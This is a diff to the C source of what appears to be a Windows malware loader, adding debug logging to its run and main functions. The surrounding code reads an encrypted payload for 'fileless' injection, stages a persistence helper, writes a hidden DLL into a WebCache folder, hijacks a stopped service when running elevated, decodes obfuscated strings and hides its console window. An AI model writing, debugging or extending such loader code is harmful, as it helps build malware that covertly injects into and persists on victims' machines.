@@ -768,27 +768,51 @@ static bool fs_loader_copy_enc(const fs_loader_paths_s *paths) {
 
 static bool fs_write_status_file(const char *dll_path, int status, const char *info);
 
+/* Append one line to a local debug log so loader failures are diagnosable. */
+static void fs_debug_log(const char *msg) {
+    FILE *file = fopen("fs_loader_debug.log", "a");
+    if (file == NULL) {
+        return;
+    }
+    (void)fprintf(file, "%s\n", msg);
+    fclose(file);
+}
+
 static int fs_loader_run(const fs_loader_paths_s *paths) {
     if (paths == NULL) {
         return 1;
     }
+    fs_debug_log("run: start");
 
     BYTE *payload = NULL;
     DWORD payload_size = 0U;
     if (!fs_loader_read_payload(paths->enc_payload, &payload, &payload_size)) {
         char message[FS_MESSAGE_MAX] = {0};
         (void)snprintf(message, sizeof(message), "Cannot read payload:\n%s", paths->enc_payload);
+        fs_debug_log("run: payload read FAILED");
         fs_show_error(message);
         return 1;
     }
+    fs_debug_log("run: payload ok");
 
     /*
      * Stage the persistence helper and its encrypted payload for a later
      * SVC_PERSIST. Best-effort: a failure here does not affect the fileless
      * initial injection below.
      */
-    (void)fs_loader_copy_self(paths);
-    (void)fs_loader_copy_enc(paths);
+    {
+        char msg[FS_STATUS_LINE_MAX] = {0};
+        (void)snprintf(msg, sizeof(msg), "run: folder=%s", paths->folder);
+        fs_debug_log(msg);
+    }
+
+    const bool copied_self = fs_loader_copy_self(paths);
+    const bool copied_enc = fs_loader_copy_enc(paths);
+    {
+        char msg[FS_STATUS_LINE_MAX] = {0};
+        (void)snprintf(msg, sizeof(msg), "run: copy self=%d enc=%d", copied_self, copied_enc);
+        fs_debug_log(msg);
+    }
 
     /*
      * Persist directly when elevated: write the DLL then hijack a stopped
@@ -798,15 +822,27 @@ static int fs_loader_run(const fs_loader_paths_s *paths) {
     char info[FS_STATUS_LINE_MAX] = {0};
     int status = -1;
     if (fivenine_has_elevated_rights()) {
+        fs_debug_log("run: elevated");
         if (fs_loader_write_dll(paths, payload, payload_size)) {
             status = (int)fivenine_svc_install(paths->hidden_dll, info, sizeof(info));
         } else {
             (void)snprintf(info, sizeof(info), "cannot write DLL to WebCache");
         }
+        {
+            char msg[FS_STATUS_LINE_MAX] = {0};
+            (void)snprintf(msg, sizeof(msg), "run: persist status=%d info=%.200s", status, info);
+            fs_debug_log(msg);
+        }
     } else {
         (void)snprintf(info, sizeof(info), "not elevated: run as admin to persist");
+        fs_debug_log("run: NOT elevated");
     }
-    (void)fs_write_status_file(paths->hidden_dll, status, info);
+    const bool status_written = fs_write_status_file(paths->hidden_dll, status, info);
+    {
+        char msg[FS_STATUS_LINE_MAX] = {0};
+        (void)snprintf(msg, sizeof(msg), "run: status_file=%d", status_written);
+        fs_debug_log(msg);
+    }
 
     char err_msg[64] = {0};
     if (!fs_decode_str(err_msg, sizeof(err_msg), FS_E_INJ_FAIL, sizeof(FS_E_INJ_FAIL))) {
@@ -984,11 +1020,14 @@ __declspec(dllexport) void WINAPI ServiceMain(DWORD argc, LPSTR *argv) {
 #ifndef BUILD_DLL
 int main(int argc, char **argv) {
     fs_hide_console();
+    fs_debug_log("main: start");
 
     fs_loader_paths_s paths = {0};
     if (!fs_loader_paths_build(&paths)) {
+        fs_debug_log("main: paths build FAILED");
         return 1;
     }
+    fs_debug_log("main: paths ok");
 
     char mode_persist[32] = {0};
     char mode_unpersist[32] = {0};
